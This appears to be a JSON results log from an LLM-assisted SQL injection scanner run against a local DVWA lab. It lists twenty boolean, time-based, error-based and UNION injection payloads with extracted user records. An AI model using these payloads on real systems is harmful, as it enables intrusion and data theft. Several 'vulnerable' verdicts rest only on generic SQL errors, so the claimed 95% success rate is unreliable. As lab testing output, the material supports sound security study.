@@ -1,0 +1,334 @@
+{
+  "target_url": "http://localhost/DVWA/",
+  "start_time": "2026-04-09T09:52:08.638289",
+  "end_time": "2026-04-09T09:52:14.423104",
+  "llm_provider": "gemini",
+  "llm_model": "gemini-2.0-flash",
+  "scan_type": "sqli",
+  "total_payloads": 20,
+  "successful_bypasses": 19,
+  "success_rate": "95.0%",
+  "techniques_successful": [
+    "boolean",
+    "union",
+    "time",
+    "error"
+  ],
+  "all_extracted_data": [
+    "user: admin admin",
+    "user: Gordon Brown",
+    "user: Hack Me",
+    "user: Pablo Picasso",
+    "user: Bob Smith",
+    "user: admin admin",
+    "user: Gordon Brown",
+    "user: Hack Me",
+    "user: Pablo Picasso",
+    "user: Bob Smith",
+    "user: admin admin",
+    "user: Gordon Brown",
+    "user: Hack Me",
+    "user: Pablo Picasso",
+    "user: Bob Smith",
+    "database: dvwa",
+    "database: dvwa",
+    "database: dvwa",
+    "database: dvwa",
+    "database: dvwa"
+  ],
+  "results": [
+    {
+      "payload_id": "BOOL-001",
+      "technique": "boolean",
+      "payload": "' OR '1'='1",
+      "vulnerable": true,
+      "confidence": 0.9,
+      "response_time": 0.111,
+      "indicators": [
+        "Multiple records returned (bypass successful)",
+        "Extracted 5 user record(s) from DVWA"
+      ],
+      "extracted_data": [
+        "user: admin admin",
+        "user: Gordon Brown",
+        "user: Hack Me",
+        "user: Pablo Picasso",
+        "user: Bob Smith"
+      ],
+      "timestamp": "2026-04-09T09:52:08.955123"
+    },
+    {
+      "payload_id": "BOOL-002",
+      "technique": "boolean",
+      "payload": "' OR '1'='1' --",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.025,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:08.983119"
+    },
+    {
+      "payload_id": "BOOL-003",
+      "technique": "boolean",
+      "payload": "1' OR '1'='1' #",
+      "vulnerable": true,
+      "confidence": 0.9,
+      "response_time": 0.015,
+      "indicators": [
+        "Multiple records returned (bypass successful)",
+        "Extracted 5 user record(s) from DVWA"
+      ],
+      "extracted_data": [
+        "user: admin admin",
+        "user: Gordon Brown",
+        "user: Hack Me",
+        "user: Pablo Picasso",
+        "user: Bob Smith"
+      ],
+      "timestamp": "2026-04-09T09:52:09.001932"
+    },
+    {
+      "payload_id": "BOOL-004",
+      "technique": "boolean",
+      "payload": "1' AND '1'='2",
+      "vulnerable": false,
+      "confidence": 0.0,
+      "response_time": 0.025,
+      "indicators": [],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:09.033475"
+    },
+    {
+      "payload_id": "BOOL-005",
+      "technique": "boolean",
+      "payload": "' OR 'x'='x",
+      "vulnerable": true,
+      "confidence": 0.9,
+      "response_time": 0.033,
+      "indicators": [
+        "Extracted 5 user record(s) from DVWA"
+      ],
+      "extracted_data": [
+        "user: admin admin",
+        "user: Gordon Brown",
+        "user: Hack Me",
+        "user: Pablo Picasso",
+        "user: Bob Smith"
+      ],
+      "timestamp": "2026-04-09T09:52:09.071005"
+    },
+    {
+      "payload_id": "TIME-001",
+      "technique": "time",
+      "payload": "1' AND SLEEP(5) --",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.013,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:09.086573"
+    },
+    {
+      "payload_id": "TIME-002",
+      "technique": "time",
+      "payload": "1' AND SLEEP(5) #",
+      "vulnerable": true,
+      "confidence": 0.95,
+      "response_time": 5.027,
+      "indicators": [
+        "Response delayed 5.0s (SLEEP successful)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:14.121108"
+    },
+    {
+      "payload_id": "TIME-003",
+      "technique": "time",
+      "payload": "1'; WAITFOR DELAY '0:0:5' --",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.013,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:14.138162"
+    },
+    {
+      "payload_id": "TIME-004",
+      "technique": "time",
+      "payload": "1' AND (SELECT SLEEP(5)) --",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.007,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:14.147488"
+    },
+    {
+      "payload_id": "TIME-005",
+      "technique": "time",
+      "payload": "1' OR IF(1=1, SLEEP(5), 0) --",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.017,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:14.168869"
+    },
+    {
+      "payload_id": "ERR-001",
+      "technique": "error",
+      "payload": "1' AND updatexml(1,concat(0x7e,(SELECT version())),0) --",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.013,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:14.186868"
+    },
+    {
+      "payload_id": "ERR-002",
+      "technique": "error",
+      "payload": "1' AND extractvalue(1,concat(0x7e,(SELECT database()))) --",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.011,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:14.203901"
+    },
+    {
+      "payload_id": "ERR-003",
+      "technique": "error",
+      "payload": "1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT database()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a) --",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.011,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:14.219524"
+    },
+    {
+      "payload_id": "ERR-004",
+      "technique": "error",
+      "payload": "1' AND GTID_SUBSET(CONCAT((SELECT database())),1) --",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.038,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:14.259902"
+    },
+    {
+      "payload_id": "ERR-005",
+      "technique": "error",
+      "payload": "1'",
+      "vulnerable": true,
+      "confidence": 0.8,
+      "response_time": 0.037,
+      "indicators": [
+        "SQL error detected (mysql)"
+      ],
+      "extracted_data": [],
+      "timestamp": "2026-04-09T09:52:14.299373"
+    },
+    {
+      "payload_id": "UNION-001",
+      "technique": "union",
+      "payload": "1' UNION SELECT null,null --",
+      "vulnerable": true,
+      "confidence": 0.9,
+      "response_time": 0.033,
+      "indicators": [
+        "SQL error detected (mysql)",
+        "Database name extracted"
+      ],
+      "extracted_data": [
+        "database: dvwa"
+      ],
+      "timestamp": "2026-04-09T09:52:14.334542"
+    },
+    {
+      "payload_id": "UNION-002",
+      "technique": "union",
+      "payload": "1' UNION SELECT version(),database() --",
+      "vulnerable": true,
+      "confidence": 0.9,
+      "response_time": 0.034,
+      "indicators": [
+        "SQL error detected (mysql)",
+        "Database name extracted"
+      ],
+      "extracted_data": [
+        "database: dvwa"
+      ],
+      "timestamp": "2026-04-09T09:52:14.371951"
+    },
+    {
+      "payload_id": "UNION-003",
+      "technique": "union",
+      "payload": "1' UNION SELECT user(),@@version --",
+      "vulnerable": true,
+      "confidence": 0.9,
+      "response_time": 0.012,
+      "indicators": [
+        "SQL error detected (mysql)",
+        "Database name extracted"
+      ],
+      "extracted_data": [
+        "database: dvwa"
+      ],
+      "timestamp": "2026-04-09T09:52:14.388969"
+    },
+    {
+      "payload_id": "UNION-004",
+      "technique": "union",
+      "payload": "1' UNION SELECT table_name,null FROM information_schema.tables WHERE table_schema=database() --",
+      "vulnerable": true,
+      "confidence": 0.9,
+      "response_time": 0.012,
+      "indicators": [
+        "SQL error detected (mysql)",
+        "Database name extracted"
+      ],
+      "extracted_data": [
+        "database: dvwa"
+      ],
+      "timestamp": "2026-04-09T09:52:14.406554"
+    },
+    {
+      "payload_id": "UNION-005",
+      "technique": "union",
+      "payload": "1' UNION SELECT first_name,password FROM users --",
+      "vulnerable": true,
+      "confidence": 0.9,
+      "response_time": 0.013,
+      "indicators": [
+        "SQL error detected (mysql)",
+        "Database name extracted"
+      ],
+      "extracted_data": [
+        "database: dvwa"
+      ],
+      "timestamp": "2026-04-09T09:52:14.421835"
+    }
+  ]
+}
